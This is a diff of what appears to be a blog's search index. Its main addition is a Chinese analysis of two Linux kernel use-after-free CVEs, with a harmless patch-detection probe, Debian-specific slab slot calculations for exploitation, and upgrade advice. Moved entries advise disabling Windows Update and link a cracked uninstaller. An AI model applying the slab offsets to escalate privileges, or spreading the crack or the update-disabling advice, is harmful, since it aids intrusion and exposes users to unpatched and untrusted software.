+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">$ uname -r</span><br><span class="line">6.12.115+deb13.1-amd64</span><br><span class="line">$ apt-cache policy linux-image-amd64 | head -3</span><br><span class="line">  Installed: 6.12.115-2</span><br><span class="line">  Candidate: 6.12.122-1          <span class="comment"># trixie-security，已含 6.12.121 的修复</span></span><br><span class="line">$ pahole -C inet_connection_sock /sys/kernel/btf/vmlinux | grep -E <span class="string">&#x27;unhashed_state|icsk_pmtu_cookie|icsk_ca_ops&#x27;</span></span><br><span class="line">	__u32                      icsk_pmtu_cookie;     /*  1236     4 */</span><br><span class="line">	const struct tcp_congestion_ops  * icsk_ca_ops;  /*  1240     8 */</span><br><span class="line"><span class="comment"># 没有 unhashed_state 这个字段 —— 6.12.115 在 6.12.121 之前，没修</span></span><br></pre></td></tr></table></figure>
+<p>判断补丁是否合入最直接的方式就是查  <code>unhashed_state</code>  字段：一条  <code>pahole</code>  命令即可完成，不需要联网或修改系统状态。修复后的内核会新增这个 1 字节成员并推动  <code>icsk_ca_ops</code>  向后偏移；当前机器里  <code>icsk_ca_ops</code>  仍位于 1240，说明 6.12.115 尚未合入修复。</p>
+<p>另一种方法是用行为探测。两处修复都会改变相应 UAPI 的返回值，已修复返回  <code>EINVAL</code>  或  <code>ENOPROTOOPT</code> ，未修复返回 0。测试程序约 70 行：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="comment">// uar_probe.c — 只看行为，不碰内存：判定内核是否含 CVE-2026-143204 / 143466 的修复</span></span><br><span class="line"><span class="comment">// 编译: gcc -O2 -Wall -o uar_probe uar_probe.c</span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;arpa/inet.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;errno.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;netinet/in.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;stdio.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;string.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;sys/socket.h&gt;</span></span></span><br><span class="line"><span class="meta">#<span class="meta-keyword">include</span> <span class="meta-string">&lt;unistd.h&gt;</span></span></span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">v4_listener</span><span class="params">(<span class="keyword">int</span> *port)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">int</span> fd = socket(AF_INET, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">a</span> = &#123;</span>.sin_family = AF_INET,</span><br><span class="line">                            .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line">    <span class="keyword">int</span> one = <span class="number">1</span>;</span><br><span class="line">    setsockopt(fd, SOL_SOCKET, SO_REUSEADDR, &amp;one, <span class="keyword">sizeof</span> one);</span><br><span class="line">    <span class="keyword">if</span> (bind(fd, (struct sockaddr *)&amp;a, <span class="keyword">sizeof</span> a) || listen(fd, <span class="number">8</span>)) <span class="keyword">return</span> <span class="number">-1</span>;</span><br><span class="line">    <span class="keyword">socklen_t</span> l = <span class="keyword">sizeof</span> a;</span><br><span class="line">    getsockname(fd, (struct sockaddr *)&amp;a, &amp;l);</span><br><span class="line">    *port = ntohs(a.sin_port);</span><br><span class="line">    <span class="keyword">return</span> fd;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">int</span> <span class="title">main</span><span class="params">(<span class="keyword">void</span>)</span> </span>&#123;</span><br><span class="line">    <span class="keyword">int</span> port;</span><br><span class="line">    <span class="keyword">int</span> srv = v4_listener(&amp;port);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">dst</span> = &#123;</span>.sin_family = AF_INET, .sin_port = htons(port),</span><br><span class="line">                              .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* A: listen() -&gt; connect(AF_UNSPEC) -&gt; connect()   [CVE-2026-143204] */</span></span><br><span class="line">    <span class="keyword">int</span> a = v4_listener(&amp;(<span class="keyword">int</span>)&#123;<span class="number">0</span>&#125;);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr</span> <span class="title">unspec</span> = &#123;</span>.sa_family = AF_UNSPEC&#125;;</span><br><span class="line">    <span class="keyword">int</span> ra = connect(a, &amp;unspec, <span class="keyword">sizeof</span> unspec);</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> ca = connect(a, (struct sockaddr *)&amp;dst, <span class="keyword">sizeof</span> dst);</span><br><span class="line">    <span class="keyword">int</span> ea = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;A rc=%d connect_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, ra, ca, ea, strerror(ea),</span><br><span class="line">           (ca != <span class="number">0</span> &amp;&amp; ea == EINVAL) ? <span class="string">&quot;PATCHED&quot;</span> : (ca == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* B: listen() -&gt; shutdown(SHUT_RDWR) -&gt; connect()   [CVE-2026-143204] */</span></span><br><span class="line">    <span class="keyword">int</span> b = v4_listener(&amp;(<span class="keyword">int</span>)&#123;<span class="number">0</span>&#125;);</span><br><span class="line">    <span class="keyword">int</span> sb = shutdown(b, SHUT_RDWR);</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> cb = connect(b, (struct sockaddr *)&amp;dst, <span class="keyword">sizeof</span> dst);</span><br><span class="line">    <span class="keyword">int</span> eb = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;B shutdown_rc=%d connect_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, sb, cb, eb, strerror(eb),</span><br><span class="line">           (cb != <span class="number">0</span> &amp;&amp; eb == EINVAL) ? <span class="string">&quot;PATCHED&quot;</span> : (cb == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    <span class="comment">/* C/D: v4-mapped 子 socket 上的 IPV6_ADDRFORM   [CVE-2026-143466] */</span></span><br><span class="line">    <span class="keyword">int</span> l6 = socket(AF_INET6, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="keyword">int</span> zero = <span class="number">0</span>, one = <span class="number">1</span>;</span><br><span class="line">    setsockopt(l6, IPPROTO_IPV6, IPV6_V6ONLY, &amp;zero, <span class="keyword">sizeof</span> zero);</span><br><span class="line">    setsockopt(l6, SOL_SOCKET, SO_REUSEADDR, &amp;one, <span class="keyword">sizeof</span> one);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in6</span> <span class="title">a6</span> = &#123;</span>.sin6_family = AF_INET6, .sin6_addr = IN6ADDR_ANY_INIT&#125;;</span><br><span class="line">    bind(l6, (struct sockaddr *)&amp;a6, <span class="keyword">sizeof</span> a6);</span><br><span class="line">    listen(l6, <span class="number">8</span>);</span><br><span class="line">    <span class="keyword">socklen_t</span> l6l = <span class="keyword">sizeof</span> a6;</span><br><span class="line">    getsockname(l6, (struct sockaddr *)&amp;a6, &amp;l6l);</span><br><span class="line">    <span class="keyword">int</span> cli = socket(AF_INET, SOCK_STREAM, <span class="number">0</span>);</span><br><span class="line">    <span class="class"><span class="keyword">struct</span> <span class="title">sockaddr_in</span> <span class="title">d6</span> = &#123;</span>.sin_family = AF_INET, .sin_port = a6.sin6_port,</span><br><span class="line">                             .sin_addr.s_addr = htonl(INADDR_LOOPBACK)&#125;;</span><br><span class="line">    connect(cli, (struct sockaddr *)&amp;d6, <span class="keyword">sizeof</span> d6);</span><br><span class="line">    <span class="keyword">int</span> child = accept(l6, <span class="literal">NULL</span>, <span class="literal">NULL</span>);</span><br><span class="line"></span><br><span class="line">    <span class="keyword">int</span> fam = AF_INET, fam0 = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">socklen_t</span> fl = <span class="keyword">sizeof</span> fam;</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> g = getsockopt(child, IPPROTO_IPV6, IPV6_ADDRFORM, &amp;fam0, &amp;fl);</span><br><span class="line">    <span class="keyword">int</span> eg = errno;</span><br><span class="line">    errno = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">int</span> s = setsockopt(child, IPPROTO_IPV6, IPV6_ADDRFORM, &amp;fam, <span class="keyword">sizeof</span> fam);</span><br><span class="line">    <span class="keyword">int</span> es = errno;</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;D getsockopt_rc=%d errno=%d(%s) val=%d =&gt; %s\n&quot;</span>, g, eg, strerror(eg), fam0,</span><br><span class="line">           (g != <span class="number">0</span> &amp;&amp; eg == ENOPROTOOPT) ? <span class="string">&quot;PATCHED&quot;</span> : (g == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line">    <span class="built_in">printf</span>(<span class="string">&quot;C setsockopt_rc=%d errno=%d(%s) =&gt; %s\n&quot;</span>, s, es, strerror(es),</span><br><span class="line">           (s != <span class="number">0</span> &amp;&amp; es == ENOPROTOOPT) ? <span class="string">&quot;PATCHED&quot;</span> : (s == <span class="number">0</span> ? <span class="string">&quot;VULNERABLE&quot;</span> : <span class="string">&quot;OTHER&quot;</span>));</span><br><span class="line"></span><br><span class="line">    close(child); close(cli); close(l6); close(b); close(a); close(srv);</span><br><span class="line">    <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>在 root 和  <code>setpriv --reuid=65534 --regid=65534 --clear-groups</code>  两种权限下运行输出完全一致，印证了触发过程不需要额外特权或 userns：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">A rc=0 connect_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br><span class="line">B shutdown_rc=0 connect_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br><span class="line">D getsockopt_rc=0 errno=0(Success) val=10 =&gt; VULNERABLE</span><br><span class="line">C setsockopt_rc=0 errno=0(Success) =&gt; VULNERABLE</span><br></pre></td></tr></table></figure>
+<p><code>val=10</code>  对应  <code>AF_INET6</code> ，符合旧实现中返回  <code>sk-&gt;sk_family</code>  的逻辑。在已修复的内核上，这四行输出应为  <code>EINVAL</code> （A/B，errno 22）和  <code>ENOPROTOOPT</code> （C/D，errno 95）。</p>
+<div class="note warning">
+<p>第一版探测程序把 D 放在 C 后面执行，结果得到  <code>D getsockopt_rc=-1 errno=95(ENOPROTOOPT)</code> ，险些误判为已修复。原因是  <code>setsockopt(IPV6_ADDRFORM)</code>  成功后  <code>socket-&gt;ops</code>  已切换为  <code>inet_stream_ops</code> ，后续  <code>getsockopt(IPPROTO_IPV6, …)</code>  不再进入  <code>do_ipv6_getsockopt()</code> ，而是落到 IPv4 默认分支返回  <code>ENOPROTOOPT</code> 。把 D 挪到 C 前面后才拿到真实的  <code>rc=0 val=10</code> 。编写内核行为探测代码时，调用顺序会直接影响判断结果。</p>
+</div>
+<p>另外也测了 classic BPF 过滤器的执行耗时。在  <code>6.12.115</code> 、2 vCPU 环境下使用  <code>BPF_PROG_TEST_RUN</code>  执行  <code>socket_filter</code> （N 条 ALU 指令加 exit，64 字节包），16 条指令平均 19 ns，1024 条平均 316 ns，4096 条（cBPF 的  <code>BPF_MAXINSNS</code>  上限）平均 1268 ns，单次执行分别为 210 ns 和 1713 ns。也就是说 classic BPF 在单包路径上最多只能拖出约 <strong>1.3 微秒</strong>的时间窗，竞态依赖的仍是双线程恰巧落在临界区几微秒的间隙内。</p>
+<h2 id="debian-13-的-tcpv6-slab-槽位复算"><a class="anchor" href="#debian-13-的-tcpv6-slab-槽位复算">#</a> Debian 13 的 TCPv6 slab 槽位复算</h2>
+<p>公开分析给出的 143466 落点方程基于 Ubuntu 26.04 内核参数。对比本机 BTF 与 slab 配置后可以看到，虽然  <code>tcp6_sock</code>  结构体总大小相同，但内部偏移和 slab 步长都不一致：</p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>本机 Debian 13・6.12.115</th>
+<th>公开目标 Ubuntu 26.04</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>sizeof(struct tcp6_sock)</code></td>
+<td>2560 B</td>
+<td>2560 B</td>
+</tr>
+<tr>
+<td><code>inet6</code>  尾巴偏移</td>
+<td>2368</td>
+<td>2432</td>
+</tr>
+<tr>
+<td><code>ipv6_pinfo.pktoptions</code>  偏移</td>
+<td>+96 → 绝对 2464</td>
+<td>+96 → 绝对 2528</td>
+</tr>
+<tr>
+<td><code>ipv6_pinfo</code>  大小</td>
+<td>144 B</td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>cred</code>  对象 /slab 步长</td>
+<td>184 B / 192 B</td>
+<td>— / 192 B</td>
+</tr>
+<tr>
+<td>TCPv6 slab</td>
+<td>order 3，12 obj，<strong>slab_size 2624</strong></td>
+<td>32 KiB，12 obj</td>
+</tr>
+<tr>
+<td>命中槽 i（j 为 cred 序号）</td>
+<td><strong>1, 3, 5, 10</strong>（j=5,11,17,0）</td>
+<td>0, 1, 8, 9</td>
+</tr>
+</tbody>
+</table>
+<p><code>/proc/slabinfo</code>  与  <code>/sys/kernel/slab/TCPv6/</code>  的数据一致： <code>object_size=2560</code> ，但因  <code>hwcache_align=1</code>  每个对象多占 64 字节，实际  <code>slab_size=2624</code> ，配置为  <code>order=3</code> 、 <code>objs_per_slab=12</code> 。计算对齐时必须使用<strong>步长 2624</strong> 而不是 2560：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">i:            0     1     2     3     4     5     6     7     8     9    10    11</span><br><span class="line">2624·i:       0  2624  5248  7872 10496 13120 15744 18368 20992 23616 26240 28864</span><br><span class="line">(+2464)%4096 2464   992  3616  2144   672  3296  1824   352  2976  1504    32  2656</span><br><span class="line">命中 cred:     —   j=5     —  j=11     —  j=17     —     —     —     —   j=0     —</span><br></pre></td></tr></table></figure>
+<p>步长变化后，命中槽位由  <code>&#123;0,1,8,9&#125;</code>  变为  <code>&#123;1,3,5,10&#125;</code> 。概率虽然还是 4/12，但<strong>槽位没有任何重合</strong>。其余未命中的 8 个槽位里，有 3 次落在  <code>cred+96</code> （ <code>session_keyring</code> ）、5 次落在  <code>cred+160</code> （ <code>group_info</code> ）。按 BTF 布局推断，命中这两处会导致  <code>xchg</code>  将指针清零，随后  <code>kfree_skb(原指针)</code>  触发 Oops 而无法提权。同一份利用代码在不同发行版上若不重新计算偏移，通常只会造成内核崩溃。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798061681018-15viy-blog_uar_143466.png?v=2" alt="Debian 13 6.12.115：tcp6_sock 尾巴偏移与 12 个 TCPv6 槽的落点复算" /></p>
+<p>相比之下，143204 依赖的堆参数在两个发行版上是一致的。Debian 13 本机的  <code>sizeof(struct sk_buff)=232</code> 、 <code>skbuff_fclone_cache</code>  对象 512、 <code>msg_msg</code>  头 48、 <code>pipe_buffer</code>  40 以及  <code>TCP</code>  缓存 2368 都与公开 PoC 中的 Ubuntu 参数相同，48+184=232 和 464 body 对应 512 对象的对齐关系在这里依然成立。</p>
+<div class="note danger">
+<p>由于  <code>IPV6_ADDRFORM</code>  被彻底移除，<strong>升级内核后仍调用它的旧程序会收到  <code>ENOPROTOOPT</code> </strong>，排查升级后兼容性报错时需要留意这一点。 <code>8cc3aef0cb19</code>  的提交说明也明确提示了 UAPI 行为变更；它附带的 pahole 输出里  <code>icsk_pmtu_cookie</code>  在 1208、 <code>unhashed_state</code>  在 1212，不同内核版本的结构体偏移存在差异，不要直接套用其他版本的偏移值。</p>
+</div>
+<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
+<ol>
+<li><strong>确认内核是否包含修复</strong>：对照  <code>uname -r</code>  与稳定版修复线（6.1.194 / 6.6.164 / 6.12.121 / 6.18.67 / 7.3.8 及以上），或运行  <code>pahole -C inet_connection_sock /sys/kernel/btf/vmlinux | grep unhashed_state</code> ，输出该字段即代表已修复。缺少 BTF 的环境可以使用前文的四项行为探针。</li>
+<li><strong>升级内核并重启</strong>：Debian 13 的 trixie-security 已提供  <code>6.12.122-1</code> （DSA-6688-1），本机  <code>apt-cache policy</code>  显示 Candidate 为  <code>6.12.122-1</code> 、Installed 为  <code>6.12.115-2</code> ，说明尚待更新；bookworm 对应 DLA-4974-1 的  <code>6.1.194-1</code> 。截至 12 月 11 日，Ubuntu 16.04–26.04 与 RHEL 7–10 尚未发布修复包，建议关注厂商公告。</li>
+<li><strong>禁用 unprivileged userns 无法缓解</strong>：两个漏洞全程只依赖常规 socket 调用，不需要  <code>CAP_NET_ADMIN</code>  或 namespace。多租户主机、CI runner 和 K8s 节点应优先更新内核。</li>
+<li><strong>容器环境评估</strong>：触发过程只用到 socket、setsockopt 和 connect，不需要特权模式或额外挂载，这些调用均在默认 seccomp 白名单内，因此只要宿主机内核未修复就会受影响。</li>
+<li><strong>升级后关注兼容性日志</strong>：若出现  <code>ENOPROTOOPT</code>  或  <code>EINVAL</code> ，通常是旧程序撞上了被移除的 UAPI 行为。建议修改代码（用  <code>SO_DOMAIN</code>  替代  <code>getsockopt(IPV6_ADDRFORM)</code> ，或改用双栈 socket），不要回滚内核。</li>
+</ol>
+<p>这台 Debian 13 机器的  <code>6.12.115</code>  处于受影响范围，计划在维护窗口升级到  <code>6.12.122-1</code>  并重启。它仅作个人使用，未运行 Docker，也没有对外提供容器或 CI 服务。前面 4 项探针只操作本机回环上的临时 socket，结束后立即关闭，没有加载内核模块或执行任何写内核内存的操作。</p>
+<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
+<ul>
+<li>Hyunwoo Kim, oss-security: Use-After-Rebirth（<span class="exturl" data-url="aHR0cHM6Ly93d3cub3BlbndhbGwuY29tL2xpc3RzL29zcy1zZWN1cml0eS8yMDI2LzEyLzA5LzEyJUVGJUJDJTg5">https://www.openwall.com/lists/oss-security/2026/12/09/12）</span></li>
+<li>V4bel/UAR，含 143204 / 143466 完整分析（<span class="exturl" data-url="aHR0cHM6Ly9naXRodWIuY29tL1Y0YmVsL1VBUiVFRiVCQyU4OQ==">https://github.com/V4bel/UAR）</span></li>
+<li>patch  <code>8cc3aef0cb19</code> ：tcp: Do not allow buggy transitions between ehash and lhash2（<span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9saW51cy84Y2MzYWVmMGNiMTk4MDQ5ODA1ZWNjMDYxYTJjYzdiNzliMGFlNDNlJUVGJUJDJTg5">https://git.kernel.org/linus/8cc3aef0cb198049805ecc061a2cc7b79b0ae43e）</span></li>
+<li>patch  <code>31c5ea8a3296</code> ：ipv6: Remove IPV6_ADDRFORM（<span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9saW51cy8zMWM1ZWE4YTMyOTZlMTQ4NmFjMzRiY2NlYTQ1MmJmZThjMGJiMWY5JUVGJUJDJTg5">https://git.kernel.org/linus/31c5ea8a3296e1486ac34bccea452bfe8c0bb1f9）</span></li>
+<li>Debian Security Tracker: CVE-2026-143466（<span class="exturl" data-url="aHR0cHM6Ly9zZWN1cml0eS10cmFja2VyLmRlYmlhbi5vcmcvdHJhY2tlci9DVkUtMjAyNi0xNDM0NjYlRUYlQkMlODk=">https://security-tracker.debian.org/tracker/CVE-2026-143466）</span></li>
+<li>Ubuntu CVE page: CVE-2026-143466，CVSS 4.0 / 7.3 High（<span class="exturl" data-url="aHR0cHM6Ly91YnVudHUuY29tL3NlY3VyaXR5L0NWRS0yMDI2LTE0MzQ2NiVFRiVCQyU4OQ==">https://ubuntu.com/security/CVE-2026-143466）</span></li>
+</ul>
+]]></content>
+      <categories>
+        <category>计算机科学</category>
+      </categories>
+      <tags>
+        <tag>漏洞分析</tag>
+        <tag>Linux内核</tag>
+        <tag>CVE-2026-143204</tag>
+        <tag>CVE-2026-143466</tag>
+        <tag>Use-After-Rebirth</tag>
       </tags>
   </entry>
   <entry>
@@ -5334,21 +5334,6 @@
       </tags>
   </entry>
   <entry>
-    <title>关闭系统更新</title>
-    <url>/2023/03/19/%E5%85%B3%E9%97%AD%E7%B3%BB%E7%BB%9F%E6%9B%B4%E6%96%B0/</url>
-    <content><![CDATA[<p>1、同时按下键盘的 Win+R 键，在弹出的运行框内输入 services.msc 后点确定。</p>
-<p>​    <img data-src="https://qa.wawacm.com/wawacdn/20230322010208.png" alt="0" /></p>
-<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010127.png" alt="0" /></p>
-<p>2、在弹出的服务窗口中向下拖找到 Windows Update 并双击打开。</p>
-<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010149.png" alt="0" /></p>
-<p>3、在弹出的窗口中点停止，再将启用类型点开改为禁用。再点开上面的恢复选项卡，将所有的失败操作改为无操作，全部改完后点确定，重启生效。</p>
-<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010208.png" alt="0" /></p>
-]]></content>
-      <tags>
-        <tag>更新</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>公告-2022/1/27</title>
     <url>/2022/01/27/%E5%85%AC%E5%91%8A-2022-1-27/</url>
     <content><![CDATA[<h1 id="1网站ssl安全"><a class="anchor" href="#1网站ssl安全">#</a> 1. 网站 SSL 安全</h1>
@@ -5378,30 +5363,19 @@
 ]]></content>
   </entry>
   <entry>
-    <title>最强卸载工具 IObit Uninstaller 特别版</title>
-    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
-    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
-<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
-<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
-<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
-<p><strong>更新日志</strong></p>
-<p>[v12.3]</p>
-<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
-<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
-<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
-<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
-<p>5. 修复了软件更新器中偶尔更新失败</p>
-<p>6. 修复了所有已知错误</p>
-<p><strong>版本特点</strong></p>
-<p>去效验、破解永久专业版，不便携绿色单文件</p>
-<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
-<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
-<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
-<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
-<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
-<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
-<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
+    <title>关闭系统更新</title>
+    <url>/2023/03/19/%E5%85%B3%E9%97%AD%E7%B3%BB%E7%BB%9F%E6%9B%B4%E6%96%B0/</url>
+    <content><![CDATA[<p>1、同时按下键盘的 Win+R 键，在弹出的运行框内输入 services.msc 后点确定。</p>
+<p>​    <img data-src="https://qa.wawacm.com/wawacdn/20230322010208.png" alt="0" /></p>
+<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010127.png" alt="0" /></p>
+<p>2、在弹出的服务窗口中向下拖找到 Windows Update 并双击打开。</p>
+<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010149.png" alt="0" /></p>
+<p>3、在弹出的窗口中点停止，再将启用类型点开改为禁用。再点开上面的恢复选项卡，将所有的失败操作改为无操作，全部改完后点确定，重启生效。</p>
+<p>​    <img data-src="https://image.wawacm.com/wawacdn/20230322010208.png" alt="0" /></p>
 ]]></content>
+      <tags>
+        <tag>更新</tag>
+      </tags>
   </entry>
   <entry>
     <title>常见电脑蓝屏解决方案</title>
@@ -5886,6 +5860,32 @@
       <tags>
         <tag>蓝屏</tag>
       </tags>
+  </entry>
+  <entry>
+    <title>最强卸载工具 IObit Uninstaller 特别版</title>
+    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
+    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
+<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
+<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
+<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
+<p><strong>更新日志</strong></p>
+<p>[v12.3]</p>
+<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
+<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
+<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
+<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
+<p>5. 修复了软件更新器中偶尔更新失败</p>
+<p>6. 修复了所有已知错误</p>
+<p><strong>版本特点</strong></p>
+<p>去效验、破解永久专业版，不便携绿色单文件</p>
+<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
+<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
+<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
+<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
+<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
+<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
+<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
+]]></content>
   </entry>
   <entry>
     <title>电脑没有声音解决方案</title>
